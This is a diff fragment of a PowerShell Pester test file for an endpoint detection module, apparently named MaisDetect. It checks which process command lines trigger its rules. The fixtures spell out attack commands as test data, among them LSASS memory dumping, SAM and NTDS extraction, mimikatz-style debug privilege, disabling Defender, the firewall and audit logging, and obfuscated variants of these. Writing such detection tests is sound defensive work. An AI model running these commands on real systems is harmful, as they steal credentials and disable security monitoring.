+        @{ R = 14; N = 'rundll32.exe'; P = 'cmd.exe'; L = 'rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 712 C:\t\x.dmp full' }
+        @{ R = 14; N = 'procdump64.exe'; P = 'cmd.exe'; L = 'procdump64 -accepteula -ma lsass.exe x.dmp' }
+        @{ R = 14; N = 'procdump64.exe'; P = 'cmd.exe'; L = 'procdump64 -accepteula -ma 712 x.dmp' }
+        @{ R = 15; N = 'reg.exe'; P = 'cmd.exe'; L = 'reg save HKLM\SAM c:\t\sam' }
+        @{ R = 15; N = 'ntdsutil.exe'; P = 'cmd.exe'; L = 'ntdsutil "ac i ntds" "ifm" "create full c:\t" q q' }
+        @{ R = 16; N = 'a.exe'; P = 'cmd.exe'; L = 'a.exe "privilege::debug" exit' }
+        @{ R = 17; N = 'powershell.exe'; P = 'cmd.exe'; L = 'powershell Set-MpPreference -DisableRealtimeMonitoring $true' }
+        @{ R = 17; N = 'net.exe'; P = 'cmd.exe'; L = 'net stop WinDefend' }
+        @{ R = 18; N = 'netsh.exe'; P = 'cmd.exe'; L = 'netsh advfirewall set allprofiles state off' }
+        @{ R = 18; N = 'cmd.exe'; P = 'explorer.exe'; L = 'cmd /c n^etsh adv^firewall set allprofiles state "off"' }
+        @{ R = 19; N = 'auditpol.exe'; P = 'cmd.exe'; L = 'auditpol /clear /y' }
+        @{ R = 19; N = 'wevtutil.exe'; P = 'cmd.exe'; L = 'wevtutil sl Security /e:false' }
+    ) {
+        InModuleScope MaisDetect.Protect -Parameters @{ N = $N; P = $P; L = $L; R = $R } {
+            (Test-MDProcessRule -LsassPid 712 -Processo ([pscustomobject]@{ Nome = $N; Pai = $P; Linha = $L; Caminho = ''; Usuario = '' })).Regra | Should -Be $R
+        }
+    }
+    It 'pega o comando escondido em base64' {
+        $b = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('Set-NetFirewallProfile -All -Enabled False'))
+        InModuleScope MaisDetect.Protect -Parameters @{ b = $b } { (Test-MDProcessRule -Processo ([pscustomobject]@{ Nome = 'powershell.exe'; Pai = ''; Linha = "powershell -enc $b"; Caminho = '' })).Regra | Should -Be 18 }
+    }
+    It 'uso normal não dispara: <L>' -ForEach @(
+        @{ N = 'netsh.exe'; L = 'netsh advfirewall show allprofiles' }, @{ N = 'netsh.exe'; L = 'netsh advfirewall set allprofiles state on' }, @{ N = 'netsh.exe'; L = 'netsh interface portproxy show all' }
+        @{ N = 'plink.exe'; L = 'plink.exe -batch -P 22 user@host ls' }, @{ N = 'ssh.exe'; L = 'ssh -i key user@host' }, @{ N = 'reg.exe'; L = 'reg query HKLM\SAM' }, @{ N = 'reg.exe'; L = 'reg export HKLM\SOFTWARE\Empresa x.reg' }
+        @{ N = 'auditpol.exe'; L = 'auditpol /get /category:*' }, @{ N = 'wevtutil.exe'; L = 'wevtutil qe Security /c:5' }, @{ N = 'net.exe'; L = 'net stop spooler' }, @{ N = 'sc.exe'; L = 'sc query WinDefend' }
+        @{ N = 'powershell.exe'; L = 'powershell Get-MpPreference' }, @{ N = 'powershell.exe'; L = 'powershell Set-MpPreference -ExclusionPath C:\Dados' }, @{ N = 'chrome.exe'; L = 'chrome.exe https://site/?q=privilege::debug' }
+        @{ N = 'notepad.exe'; L = 'notepad C:\lsass-dump.txt' }, @{ N = 'procdump.exe'; L = 'procdump -ma 4711 app.dmp' }, @{ N = 'robocopy.exe'; L = 'robocopy D:\Dados E:\Backup /mir' }, @{ N = 'java.exe'; L = 'java -jar client.jar server R1' }
+        @{ N = 'cmd.exe'; L = 'cmd /c dir' }, @{ N = 'taskkill.exe'; L = 'taskkill /im excel.exe /f' }, @{ N = 'conhost.exe'; L = 'conhost.exe 0xffffffff'; P = 'wsmprovhost.exe' }
+    ) {
+        InModuleScope MaisDetect.Protect -Parameters @{ N = $N; L = $L; P = "$P" } { Test-MDProcessRule -LsassPid 712 -Processo ([pscustomobject]@{ Nome = $N; Pai = $P; Linha = $L; Caminho = ''; Usuario = '' }) | Should -BeNullOrEmpty }
+    }
+    It 'serviço suspeito (<S>): <C>' -ForEach @(
+        @{ C = '%COMSPEC% /C echo x > \\127.0.0.1\C$\x'; S = $true }, @{ C = 'powershell -nop -w hidden'; S = $true }, @{ C = 'C:\Windows\aBcDeFgH.exe'; S = $true }, @{ C = 'C:\Users\Public\a.exe'; S = $true }, @{ C = '\\10.0.0.5\s\a.exe'; S = $true }
+        @{ C = '"C:\Program Files\Empresa\app.exe" -svc'; S = $false }, @{ C = 'C:\Windows\System32\svchost.exe -k netsvcs'; S = $false }, @{ C = 'C:\ProgramData\Microsoft\Windows Defender\Definition Updates\x\MpKslDrv.sys'; S = $false }
+        @{ C = '\??\C:\Windows\system32\drivers\x.sys'; S = $false }, @{ C = 'C:\Program Files\cmder\cmderx.exe'; S = $false }
+    ) { InModuleScope MaisDetect.Protect -Parameters @{ C = $C; S = $S } { [bool](Test-MDSuspectService -Nome 'x' -Caminho $C) | Should -Be $S } }
+    It 'varredura: 20 máquinas na mesma porta em 1 minuto, não 19 nem endereços de fora' {
+        InModuleScope MaisDetect.Protect {
+            $e = @{ Portas = @{} }; $t = Get-Date
+            Test-MDInternalScan -Estado $e -Agora $t -Conexoes @(1..19 | ForEach-Object { [pscustomobject]@{ Ip = "10.0.0.$_"; Porta = 445 } }) | Should -BeNullOrEmpty
+            Test-MDInternalScan -Estado $e -Agora $t -Conexoes @(1..50 | ForEach-Object { [pscustomobject]@{ Ip = "203.0.113.$_"; Porta = 443 } }) | Should -BeNullOrEmpty
+            (Test-MDInternalScan -Estado $e -Agora $t.AddSeconds(15) -Conexoes @([pscustomobject]@{ Ip = '10.0.0.20'; Porta = 445 })).Quantas | Should -Be 20
+            Test-MDInternalScan -Estado $e -Agora $t.AddSeconds(90) -Conexoes @() | Should -BeNullOrEmpty
+        }
+    }
+    It 'pausa o programa só com a regra ativada' {
+        InModuleScope MaisDetect.Protect {
+            Mock Suspend-MDProcess { [pscustomobject]@{ Id = 'abc' } }
+            $pol = Get-MDDefaultPolicy; $e = New-MDRuleState
+            Invoke-MDRuleHit -Regra 14 -Policy $pol -Estado $e -Texto 'x' -ProcessId 999 | Should -Be 'Pausou o programa'
+            Invoke-MDRuleHit -Regra 12 -Policy $pol -Estado $e -Texto 'x' -ProcessId 999 | Should -Be 'Só observou'
+            $pol.Regras.Estagios = [pscustomobject]@{ '14' = 'Desligado' }
+            Invoke-MDRuleHit -Regra 14 -Policy $pol -Estado $e -Texto 'x' -ProcessId 999 | Should -Be ''
+            Should -Invoke Suspend-MDProcess -Times 1 -Exactly
+        }
+    }
+    It 'o teste do painel é reconhecido só com a linha exata' {
+        InModuleScope MaisDetect.Protect {
+            $arg = '/d /c rem MaisDetect-teste-abc netsh advfirewall set allprofiles state off'
+            [IO.File]::WriteAllText((Get-MDRuleTestPath), (ConvertTo-Json -Compress -Depth 4 @{ Itens = @(@{ Id = 'abc'; Regra = 18; Argumentos = $arg }) }))
+            (Test-MDRuleTestLine "`"C:\Windows\System32\cmd.exe`" $arg").Regra | Should -Be 18
+            Test-MDRuleTestLine "`"C:\Windows\System32\cmd.exe`" /c netsh advfirewall set allprofiles state off & rem $arg" | Should -BeNullOrEmpty
+            (Get-Item (Get-MDRuleTestPath)).LastWriteTime = (Get-Date).AddMinutes(-6)
+            Test-MDRuleTestLine "`"C:\Windows\System32\cmd.exe`" $arg" | Should -BeNullOrEmpty
+            $s = Test-MDInternalSimulation -Policy (Get-MDDefaultPolicy); $s[1] | Should -BeTrue; $s[2] | Should -BeTrue; $s[3] | Should -BeTrue
+        }
+    }
+    It 'regra em Observar: ransomware, minerador e IP de fora só avisam' {
+        InModuleScope MaisDetect.Protect {
+            Mock Suspend-MDProcess { }; Mock New-NetFirewallRule { }
+            $pol = Get-MDDefaultPolicy; $pol.Regras.Estagios = [pscustomobject]@{ '21' = 'Observar'; '24' = 'Observar'; '27' = 'Observar' }
+            Invoke-MDRansomwareResponse -Motivo 'x' -ProcessId 999 -Policy $pol -Evidencia Cifra -Confirm:$false
+            [void](Invoke-MDMiningResponse -Deteccao ([pscustomobject]@{ Pid = 999; Nome = 'm.exe'; Caminho = ''; Motivo = 'x'; Forte = $true; Ips = @(); Cpu = 0 }) -Policy $pol -Confirm:$false)
+            Invoke-MDSentinelBlock -Decisao ([pscustomobject]@{ Ip = '203.0.113.5'; Fonte = 'x'; Motivo = 'y' }) -Policy $pol -Estado (New-MDBruteForceState) -Contadores @{ IpsBloqueados = 0 }
+            Should -Invoke Suspend-MDProcess -Times 0; Should -Invoke New-NetFirewallRule -Times 0
+            @(Get-MDAction).Count | Should -Be 0
+            @((Get-MDRegistro).Itens | Where-Object Acao -eq 'Só observou').Count | Should -Be 3
+        }
     }
 }
